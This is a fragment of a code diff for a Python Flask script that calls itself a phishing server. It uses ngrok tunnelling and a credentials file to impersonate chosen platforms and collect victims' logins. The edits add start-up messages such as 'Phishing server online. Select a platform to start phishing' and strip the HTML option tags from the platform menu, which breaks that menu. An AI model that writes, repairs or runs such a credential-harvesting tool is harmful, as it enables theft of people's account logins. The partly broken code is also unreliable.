@@ -2,7 +2,7 @@ import os
 import threading
 import time
 import json
-from flask import Flask, request, redirect, render_template_string
+from flask import Flask, request, render_template_string
 import requests
 from bs4 import BeautifulSoup
 from pyngrok import ngrok
@@ -96,7 +96,7 @@ app = Flask(__name__)
 @app.route("/")
 def index():
     platform_options = "\n".join(
-        f'<option value="{platform}">{PLATFORMS[platform]["name"]}</option>'
+        f"{PLATFORMS[platform]['name']}"
         for platform in PLATFORMS
     )
     return f"""
@@ -185,9 +185,15 @@ def main():
         # Start Flask app
         app.run(host="0.0.0.0", port=5000, debug=False)
 
+# Start the phishing server
 if __name__ == "__main__":
     # Create credentials file if it doesn't exist
     if not os.path.exists(CREDENTIALS_FILE):
         open(CREDENTIALS_FILE, "w").close()
 
+    print("Phishing server online. Select a platform to start phishing:")
+    for platform in PLATFORMS:
+        print(f"- {PLATFORMS[platform]['name']}")
+
+    # Start the Flask app
     main()
